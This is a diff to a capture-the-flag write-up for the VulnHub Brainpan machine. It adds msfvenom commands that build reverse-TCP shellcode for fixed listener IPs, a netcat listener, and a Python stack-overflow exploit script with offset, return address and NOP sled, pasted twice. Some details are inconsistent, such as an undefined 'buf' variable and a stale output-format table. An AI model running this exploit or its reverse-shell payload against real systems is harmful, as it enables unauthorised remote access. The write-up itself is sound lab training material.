@@ -30,7 +30,7 @@ Unlike traditional web application exploitation, this machine provides an opport
 **Difficulty:** Intermediate  
 **Platform:** VulnHub  
 **Attacker Machine:** Kali Linux  
-**Debugger:** x32dbg
+**Debugger:** Immunity
 
 ---
 
@@ -384,17 +384,47 @@ Metasploit's `msfvenom` utility was used to generate a Linux x86 reverse TCP she
 ```bash
 msfvenom --list=encoder
 ```
+### Establishing a Listener
 
-### Generating the Payload
+Before executing the exploit, a Netcat listener was started on Kali:
 
 ```bash
-msfvenom \
--p linux/x86/shell_reverse_tcp \
-LHOST=<listener-ip> \
-LPORT=443 \
--b '\x00' \
--e x86/shikata_ga_nai \
--f c
+nc -lvnp 443
+```
+
+### Generate Shell Code/Test On WindowsVM
+```bash
+msfvenom -p windows/shell_reverse_tcp LHOST=192.168.155.147 LPORT=443 EXITFUNC=thread -b "\x00" -e x86/shikata_ga_nai -f py
+```
+### Test on Windows First
+```python
+import socket
+
+ip = "10.10.208.148"
+port = 9999
+
+offset = 524
+overflow = "A" * offset
+retn = "\xf3\x12\x17\x31" 
+padding = "\x90" * 16
+
+# -- Paste Generated Shell Code Here --
+
+payload = buf
+postfix = ""
+
+buffer = overflow + retn + padding + payload + postfix
+
+s = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
+
+try:
+    s.connect((ip, port))
+    s.recv(1024)
+    print("Sending evil buffer...")
+    s.send(buffer + "\r\n")
+    print("Done!")
+except:
+    print("Could not connect.")
 ```
 
 **Payload Configuration:**
@@ -408,7 +438,7 @@ LPORT=443 \
 | Encoder | x86/shikata_ga_nai |
 | Output Format | C byte array |
 
-The generated shellcode was copied into the Python exploit script.
+The generated Brainpan CTF shellcode was copied into the Python exploit script(don't forget to change IP).
 
 ---
 
@@ -423,43 +453,52 @@ The payload consists of:
 3. **NOP Sled:** A sequence of NOP instructions to provide a landing area.
 4. **Shellcode:** The generated reverse shell payload.
 
+### Generating the BrainpanCTF Payload
+
+```bash
+msfvenom -p linux/x86/shell_reverse_tcp LPORT=443 LHOST=10.11.23.211 -f py -v shellcode -a x86 –platform Linux -b "\x00"
+```
+
 ### Exploit Script
 
 ```python
 import socket
 
-shell_code = (
-    b"<generated-shellcode>"
-)
+ip = "10.10.208.148"
+port = 9999
+
+offset = 524
+overflow = "A" * offset
+retn = "\xf3\x12\x17\x31" 
+padding = "\x90" * 16
+
+# -- Paste Generated Shell Code Here --
+
+payload = buf
+postfix = ""
+
+buffer = overflow + retn + padding + payload + postfix
 
 s = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
-s.connect(('<target-ip>', 9999))
 
-payload = (
-    b"A" * 524 +
-    b"<little-endian-jmp-address>" +
-    b"\x90" * 16 +
-    shell_code
-)
-
-s.send(payload)
-s.close()
+try:
+    s.connect((ip, port))
+    s.recv(1024)
+    print("Sending evil buffer...")
+    s.send(buffer + "\r\n")
+    print("Done!")
+except:
+    print("Could not connect.")
 ```
 
-The JMP ESP address must be converted into little-endian byte order before being inserted into the payload.
+The JMP ESP(retn)address must be converted into little-endian byte order before being inserted into the payload.
 
-### Establishing a Listener
-
-Before executing the exploit, a Netcat listener was started on Kali:
-
-```bash
-nc -lvnp 443
-```
+Make sure listener is setup.
 
 The exploit was then executed:
 
 ```bash
-python3 exploit.py
+python2 exploit.py
 ```
 
 If the exploit succeeds, the target should establish a reverse connection to the Kali listener, providing an interactive shell.
